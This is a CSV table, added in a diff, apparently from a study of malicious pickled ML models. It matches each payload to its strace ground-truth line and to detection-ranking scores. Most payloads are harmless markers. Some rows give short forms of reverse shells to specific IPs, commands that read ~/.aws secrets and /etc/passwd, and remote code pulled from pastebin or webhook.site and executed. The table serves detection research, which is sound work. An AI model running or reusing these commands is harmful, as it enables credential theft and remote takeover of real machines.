@@ -1,0 +1,26 @@
+Static group id,Static traces,Payload inside exec() string,MalHug API visible in the string,Dynamic GT line (strace),Dynamic logs,Tree: mean rank of GT line,Tree top-1 %,Tree top-3 %,Chain size (calls)
+58f0d3e7,208,reverse shell to 192.248.1.167:4242,,connect 192.248.1.167:4242,208,1.01,99,100,1
+778f8cc4,115,"exec(print(""Hello, I am Gorden Ramsey!""))",exec,"write fd1 ""Hello, I am Gorden Ramsey!""",115,1,100,100,1
+2f69c74b,91,"posix.system(""cat ~/.aws/secrets"")",posix.system,execve sh -c cat ~/.aws/secrets,91,1,100,100,6
+a6d72446,74,exec(urllib ... pastebin.com/raw/sVvZph7V),exec,sendmmsg (DNS) pastebin,74,1.03,99,100,1
+89306ecd,58,webbrowser.open('https://www.protectai.com'); print('Malicious code!'),webbrowser.open,NO GT LINE (browser launch: browser.sh -> node --openExternal),58,,,,
+74945099,52,"webbrowser.open(""https://pramuwaskito.org/hacker/"")",webbrowser.open,execve node ... --openExternal,52,2,0,100,8
+a2d6607f,42,reverse shell to 136.243.156.104:24829,,connect 136.243.156.104:24829,42,1,100,100,1
+88310d31,37,"exec(print(""###### HACKING FOR THEM"") + webbrowser.open(""https://ubs.com""))",exec; webbrowser.open,"write fd1 ""###### HACKING FOR THEM $$$$$$$""",37,7.05,0,0,11
+454d5935,34,"exec(print(""PWNED""))",exec,"write fd1 ""PWNED""",34,1,100,100,1
+931e268a,30,"posix.system(""touch ~/hacked-by-retr0reg"")",posix.system,execve sh -c touch ~/hacked-by-retr0reg,30,1,100,100,3
+7f183ba4,28,"posix.system(""touch HACKED"")",posix.system,execve sh -c touch HACKED,30,1,100,100,3
+43f24c8a,21,os.system('cat /etc/passwd'),os.system,execve sh -c cat /etc/passwd,21,1,100,100,3
+09ce3407,20,"exec(webbrowser.open(""https://ykilcher.com/pickle""))",exec; webbrowser.open,execve node ... --openExternal,20,3,0,100,8
+c1ba5bc0,18,"a = 7; b = 10; print(""Sum = "", a + b)  (benign control)",,"NO GT LINE (harmless print, no malicious behaviour)",18,,,,
+4777c1f0,18,print('Model PWNED!'),,"write fd1 ""Model PWNED!""",18,1,100,100,1
+0d24cc82,17,"os.system(""echo I can run any code I want here"")",os.system,"write fd1 ""I can run any code I want here""",17,2,0,100,1
+773e3fa4,17,"exec(open('YOUAREHACKED.txt','w').write(...))",exec,openat YOUAREHACKED.txt,17,1,100,100,1
+387102e7,17,runpy._run_code(requests.get(webhook.site/...)),runpy._run_code,sendmmsg (DNS) webhook.site,17,1,100,100,1
+fe7bf283,17,"posix.system(""touch malware.1"")",posix.system,execve sh -c touch malware.1,17,1,100,100,3
+94cdbf09,16,urllib.request.urlopen(eozlys11waso3oz.m.pipedream.net),,sendmmsg (DNS) eozlys11waso3oz,16,1,100,100,1
+e22276ae,15,posix.system(python3 -c reverse shell to 127.0.0.1:4444),posix.system,"execve sh -c python3 -c 'import socket,...'",15,1,100,100,6
+841b6e08,15,print('This statement was printed through a call to Python's eval() function'),,"write fd1 ""This statement was printed through ...""",15,1,100,100,1
+471c813c,14,"posix.system(""cat ~/aws/temp_secrets"")",posix.system,execve sh -c cat ~/aws/temp_secrets,14,1,100,100,6
+6566d666,14,"open('p0wn3d.txt','w+').close()",,openat p0wn3d.txt,14,1,100,100,1
+97968be6,12,"open(""/tmp/1"",""w"").write(""a"")",,openat /tmp/1,12,1,100,100,1
